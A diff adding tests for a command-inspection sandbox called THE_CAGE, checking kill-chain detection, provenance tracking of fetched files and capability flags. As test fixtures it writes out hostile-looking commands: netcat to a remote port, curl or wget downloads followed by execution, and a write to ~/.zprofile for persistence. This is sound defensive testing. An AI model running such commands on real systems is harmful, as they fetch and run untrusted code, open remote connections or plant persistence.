@@ -315,10 +315,68 @@ def test_ui_unban():
     print("  sessions + unban  OK")
 
 
+def test_sessions_replay():
+    rows = ["a\t0\twhoami", "a\t5\tfind / -name x", "a\t9\tcurl http://x/y", "a\t12\tnc 10.0.0.1 4444",
+            "a\t13\tls", "b\t0\tls", "c\t0\twhoami", "c\t100\tnc 10.0.0.1 4444", "bad line"]
+    r = run(["--inspect-sessions", "-"], inp="\n".join(rows) + "\n")
+    out = [json.loads(x) for x in r.stdout.splitlines()]
+    check(r.returncode == 0 and len(out) == len(rows), "sessions: one JSON line per input: %r" % r.stdout)
+    check([o.get("deny") for o in out[:6]] == [False, False, False, True, True, False], "sessions: chain denied at EXEC: %r" % out)
+    check(out[3]["rule"] == "kill-chain STAGING->EXEC_EXFIL" and out[3]["quarantined"], "sessions: kill-chain reason")
+    check(out[4]["pre_quarantined"] and out[4]["rule"] == "session quarantined", "sessions: quarantined session refused first")
+    check(out[5]["phase"] == "IDLE", "sessions: other session unaffected")
+    check(out[7]["deny"] is False and out[7]["phase"] in ("IDLE", "EXEC_EXFIL"), "sessions: window expiry does not chain")
+    check("error" in out[8], "sessions: malformed line reported")
+    r = run(["--inspect-sessions", "-", "--no-fsm"], inp="\n".join(rows[:5]) + "\n")
+    check(not any(json.loads(x)["deny"] for x in r.stdout.splitlines()), "sessions: --no-fsm never chains")
+    print("  sessions replay   OK")
+
+
+def test_provenance():
+    def seq(cmds, extra=()):
+        rows = "".join("s\t%d\t%s\n" % (i * 2, c) for i, c in enumerate(cmds))
+        r = run(["--inspect-sessions", "-"] + list(extra), inp=rows)
+        return [json.loads(x) for x in r.stdout.splitlines()]
+    o = seq(["gcc -o a.out main.c", "./a.out", "./a.out --test"])
+    check(not any(x["deny"] for x in o), "provenance: build-and-run is allowed: %r" % o)
+    o = seq(["gcc -o a.out main.c", "./a.out"], ["--no-provenance"])
+    check(o[1]["deny"], "provenance: --no-provenance restores the plain FSM verdict")
+    o = seq(["curl -o inst.sh https://e.com/i.sh", "chmod +x inst.sh", "./inst.sh"])
+    check(o[2]["deny"] and "runs fetched inst.sh" in o[2]["rule"], "provenance: fetched file run is denied and named: %r" % o[2])
+    o = seq(["wget https://e.com/tool.tgz", "bash tool.tgz"])
+    check(o[1]["deny"] and "runs fetched tool.tgz" in o[1]["rule"], "provenance: wget URL basename is linked")
+    o = seq(["whoami", "gcc -o p p.c", "./p"])
+    check(o[2]["deny"], "provenance: recon first means a local build is NOT excused")
+    o = seq(["curl -o p http://x/p", "gcc -o p p.c", "./p"])
+    check(not o[2]["deny"], "provenance: last definition wins (p was rebuilt locally)")
+    o = seq(["curl -o x http://h/x", "./other"])
+    check(o[1]["deny"], "provenance: an unlinked executable keeps the full price")
+    print("  provenance        OK")
+
+
+def test_caps():
+    r = run(["--inspect", "echo x >> ~/.zprofile"])
+    check("DENY" in r.stdout and "cap:persist" in r.stdout, "caps: persistence write denied by default: %r" % r.stdout[:200])
+    r = run(["--inspect", "echo x >> ~/.zprofile", "--caps", "none"])
+    check("ALLOW" in r.stdout, "caps: --caps none switches the detector off")
+    r = run(["--inspect", "echo x >> ~/.zprofile", "--caps", "exfil"])
+    check("ALLOW" in r.stdout, "caps: only the listed classes run")
+    r = run(["--inspect", "cp a /usr/local/bin/b"])
+    check("ALLOW" in r.stdout, "caps: syswrite is opt-in")
+    r = run(["--inspect", "cp a /usr/local/bin/b", "--caps", "syswrite"])
+    check("DENY" in r.stdout and "cap:syswrite" in r.stdout, "caps: syswrite when asked for")
+    r = run(["--inspect", "ls", "--caps", "bogus"])
+    check(r.returncode == 2, "caps: bad class list is rejected")
+    print("  capability flags  OK")
+
+
 if __name__ == "__main__":
     print("THE_CAGE Phase 7-9 CLI tests (%s)" % BIN)
     test_inspect_modes()
     test_batch()
+    test_sessions_replay()
+    test_provenance()
+    test_caps()
     test_killchain_stdio()
     test_tools_stdio()
     test_hybrid_stdio()
